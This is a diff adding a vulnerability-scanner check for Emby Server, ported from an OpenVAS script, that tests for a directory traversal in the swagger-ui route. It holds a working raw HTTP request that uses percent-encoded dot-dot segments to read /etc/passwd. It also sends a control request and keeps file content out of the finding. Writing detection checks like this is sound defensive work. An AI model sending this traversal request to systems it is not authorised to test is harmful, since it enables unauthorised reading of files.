@@ -1,0 +1,105 @@
+# Emby Server <= 3.2.5 directory traversal via the swagger-ui static route (Linux)
+#
+# The static file handler for /emby/swagger-ui/ joins the decoded request path onto
+# its directory without removing dot-dot segments, so percent-encoded slashes let a
+# request climb out of the web root and read any file the server account can read.
+#
+# Detection (benign, read-only): GET the traversal path to /etc/passwd with a verbatim
+# request line (an HTTP client would normalise the encoded slashes) and match the
+# uid-0 line. QoD 75.
+#
+# Improvements over the source NASL: a control request (same URL, the swagger-ui
+# route replaced by a random absent one, still ending in passwd) must come back WITHOUT file content, so a blanket
+# responder or a honeypot is not reported (fail-closed: no control reply, no
+# finding); no file content is put in the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_emby_media_dir_trav_lin.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.107099, GPL-2.0-only).
+uid: 5cfaca48-45d0-4772-b37e-173dfaef2d90
+name: "Emby Server swagger-ui directory traversal file disclosure (Linux)"
+description: |
+  Tests an Emby media server for the directory traversal in its swagger-ui static
+  file route that lets an unauthenticated client read files outside the web root.
+  The feed sends a raw GET request for /emby/swagger-ui/ followed by a run of
+  percent-encoded dot-dot segments and etc/passwd. The root entry of /etc/passwd
+  in the reply confirms the read. A control request with an absent random route
+  in place of swagger-ui must not return file content, so a server that answers every
+  request with the same content is not reported. Only /etc/passwd is read and no
+  file content is included in the evidence.
+cves: []
+severity: high
+cvss: 7.5
+category: file-read
+confidence_base: 0.30
+tags: [emby, media-server, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://emby.media/"
+  # OpenVAS/Greenbone NASL 2017/gb_emby_media_dir_trav_lin.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-path
+    action: set_var
+    var_name: trav_path
+    var_value: "/%2femby%2fswagger-ui%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd"
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: read-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /%2femby%2fswagger-ui%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: probe
+
+  - id: content
+    action: script
+    code: |
+      type_of(probe.banner) == "string" && ereg("^HTTP/1\\.[01] 200", probe.banner) && egrep("(?m)^root:[^:\\r\\n]*:0:[01]:", probe.banner) != ""
+    store_as: hit
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /%2femby%2fnoctis-{{oob_token}}%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "hit"
+    store_as: ctrl
+
+  - id: control-content
+    action: script
+    code: |
+      type_of(ctrl.banner) != "string" || egrep("(?m)^[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:", ctrl.banner) != ""
+    condition: "hit"
+    store_as: ctrl_hit
+
+  # the source is a constant, never the reply: the file content must not become evidence.
+  - id: report
+    action: match
+    source: trav_path
+    pattern: "etc%2fpasswd$"
+    condition: "hit && ctrl.connected && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Emby Server swagger-ui directory traversal file disclosure (Linux)"
+        description: "An unauthenticated request for the swagger-ui route with percent-encoded dot-dot segments returned the contents of /etc/passwd, while the same request through an absent route did not. Any other file the Emby server account can read can be retrieved the same way."
+        remediation: "Upgrade Emby Server to a release newer than 3.2.5 that rejects traversal sequences in the static file route, and run the service with a least-privilege account."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "swagger-ui traversal returned the root entry of /etc/passwd; control through an absent route returned no file content"
+      stop: true
